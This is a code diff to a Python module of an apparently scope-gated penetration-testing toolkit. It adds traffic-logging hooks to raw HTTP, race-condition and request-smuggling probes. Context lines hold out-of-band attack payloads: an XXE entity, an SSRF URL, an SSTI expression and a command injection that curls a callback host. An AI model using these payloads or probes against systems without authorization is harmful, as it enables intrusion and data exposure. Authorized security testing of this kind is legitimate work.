@@ -18,6 +18,7 @@ import ssl
 import threading
 from dataclasses import dataclass
 import time
+from typing import Callable
 from urllib.parse import urlsplit
 
 from blackex_artex.gate import escopo_permite, RECUSA
@@ -38,10 +39,13 @@ class RespostaRaw:
     corpo: str = ""
     raw: str = ""
     erro: str = ""
+    troca_id: int | None = None
 
 
 def raw_http(url: str, requests: list[str], timeout: float = 15.0,
-             tls: bool | None = None) -> list[RespostaRaw]:
+             tls: bool | None = None,
+             on_exchange: Callable[[str, RespostaRaw], int | None] | None = None
+             ) -> list[RespostaRaw]:
     """Envia requests HTTP CRUS (bytes exatos) na MESMA conexao.
 
     `requests` sao strings completas ("GET /path HTTP/1.1\\r\\nHost: x\\r\\n\\r\\n").
@@ -54,6 +58,21 @@ def raw_http(url: str, requests: list[str], timeout: float = 15.0,
     porta = sp.port or (443 if (sp.scheme == "https") else 80)
     if tls is None:
         tls = sp.scheme == "https"
+
+    def enviar(_url: str) -> list[RespostaRaw]:
+        return _raw_http_send(host, porta, requests, timeout, tls, on_exchange)
+
+    try:
+        from blackex_decepticon.ofensivo import _governador
+        return _governador().chamar(url, enviar)
+    except (OSError, RuntimeError, ValueError, ssl.SSLError) as e:
+        return [RespostaRaw(erro=f"{type(e).__name__}: {e}")]
+
+
+def _raw_http_send(host: str, porta: int, requests: list[str], timeout: float,
+                   tls: bool,
+                   on_exchange: Callable[[str, RespostaRaw], int | None] | None
+                   ) -> list[RespostaRaw]:
     saidas: list[RespostaRaw] = []
     sock = None
     try:
@@ -72,7 +91,7 @@ def raw_http(url: str, requests: list[str], timeout: float = 15.0,
             while time.monotonic() < deadline:
                 try:
                     bloco = sock.recv(65536)
-                except socket.timeout:
+                except TimeoutError:
                     break
                 if not bloco:
                     break
@@ -99,20 +118,22 @@ def raw_http(url: str, requests: list[str], timeout: float = 15.0,
                         status = int(partes[1])
                     except ValueError:
                         status = 0
-            saidas.append(RespostaRaw(status=status, corpo=texto.split("\r\n\r\n", 1)[-1],
-                                      raw=texto[:60_000]))
-    except Exception as e:
+            resposta = RespostaRaw(status=status,
+                                   corpo=texto.split("\r\n\r\n", 1)[-1],
+                                   raw=texto[:60_000])
+            if on_exchange is not None:
+                resposta.troca_id = on_exchange(req, resposta)
+            saidas.append(resposta)
+    except (OSError, RuntimeError, ValueError, ssl.SSLError, TimeoutError) as e:
         saidas.append(RespostaRaw(erro=f"{type(e).__name__}: {e}"))
     finally:
         if sock:
-            try:
-                sock.close()
-            except Exception:
-                pass
+            sock.close()
     return saidas
 
 
-def race_http(url: str, request: str, n: int = 20, timeout: float = 15.0) -> dict:
+def race_http(url: str, request: str, n: int = 20, timeout: float = 15.0,
+              on_exchange: Callable[[str, RespostaRaw], int | None] | None = None) -> dict:
     """N requests SIMULTANEOS do mesmo pacote (condicao de corrida).
     Mede o espalhamento de tempo e as respostas diferentes."""
     sp = urlsplit(url)
@@ -123,12 +144,13 @@ def race_http(url: str, request: str, n: int = 20, timeout: float = 15.0) -> dic
 
     def um(idx: int) -> None:
         t0 = time.monotonic()
-        rs = raw_http(url, [request], timeout=timeout)
+        rs = raw_http(url, [request], timeout=timeout, on_exchange=on_exchange)
         dt = (time.monotonic() - t0) * 1000
         with lock:
             resultados.append({"i": idx, "status": rs[0].status if rs else 0,
                                "dt_ms": round(dt, 1),
-                               "len": len(rs[0].corpo) if rs else 0})
+                               "len": len(rs[0].corpo) if rs else 0,
+                               "traffic_id": rs[0].troca_id if rs else None})
 
     inicio = time.monotonic()
     threads = [threading.Thread(target=um, args=(i,)) for i in range(max(1, min(n, 50)))]
@@ -145,6 +167,8 @@ def race_http(url: str, request: str, n: int = 20, timeout: float = 15.0) -> dic
             "janela_ms": round(janela, 1),
             "statuses": sorted(set(statuses)),
             "respostas_distintas": respostas_distintas,
+            "traffic_ids": sorted(r["traffic_id"] for r in resultados
+                                   if r["traffic_id"] is not None),
             # corrida provavel: respostas distintas dentro de uma janela curta
             "corrida_provavel": respostas_distintas > 1 and janela < 1000}
 
@@ -164,7 +188,7 @@ def oob_probe(url: str, param: str, valor: str, callback_host: str = "",
         "xxe": f'<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "http://{dominio}/x">]><r>&x;</r>',
         "ssrf": f"http://{dominio}/probe",
         "cmd": f"; curl http://{dominio}/cmd; #",
-        "ssti": f"{{{{ ''.__class__.__mro__[1].__subclasses__() }}}}",  # placeholder seguro
+        "ssti": "{{ ''.__class__.__mro__[1].__subclasses__() }}",  # placeholder seguro
     }
     escolhido = {"xxe": payloads["xxe"], "ssrf": payloads["ssrf"],
                  "cmd": payloads["cmd"]}.get(param.lower(), payload_ssti_ou_vazio())
@@ -181,11 +205,12 @@ def payload_ssti_ou_vazio() -> str:
 
 
 def desync_probe(host: str, porta: int = 80, tls: bool = False,
-                 timeout: float = 10.0) -> dict:
+                 timeout: float = 10.0,
+                 on_exchange: Callable[[str, RespostaRaw], int | None] | None = None
+                 ) -> dict:
     """Diferencial de desincronizacao (CL.TE / TE.CL / TE.TE) decidido em
     codigo: tres requests na mesma conexao, compara os tempos/status."""
     _checar(host)
-    corpo = "x"
     base = (f"POST / HTTP/1.1\r\nHost: {host}\r\nContent-Type: "
             f"application/x-www-form-urlencoded\r\n")
     variantes = {
@@ -195,14 +220,18 @@ def desync_probe(host: str, porta: int = 80, tls: bool = False,
     }
     tempos: dict[str, float] = {}
     statuses: dict[str, int] = {}
+    traffic_ids: dict[str, int | None] = {}
+    target_url = f"{'https' if tls else 'http'}://{host}:{porta}/"
     for nome, req in variantes.items():
         t0 = time.monotonic()
-        rs = raw_http(f"{'https' if tls else 'http'}://{host}:{porta}/", [req],
-                      timeout=timeout, tls=tls)
+        rs = raw_http(target_url, [req], timeout=timeout, tls=tls,
+                      on_exchange=on_exchange)
         tempos[nome] = round((time.monotonic() - t0) * 1000, 1)
         statuses[nome] = rs[0].status if rs else 0
+        traffic_ids[nome] = rs[0].troca_id if rs else None
     desigual = len(set(statuses.values())) > 1 or (
         max(tempos.values()) - min(tempos.values()) > 2000)
     return {"tempos_ms": tempos, "statuses": statuses,
+            "traffic_ids": traffic_ids,
             "desync_provavel": desigual,
             "nota": "confirmacao exige fechamento de conexao e re-teste"}
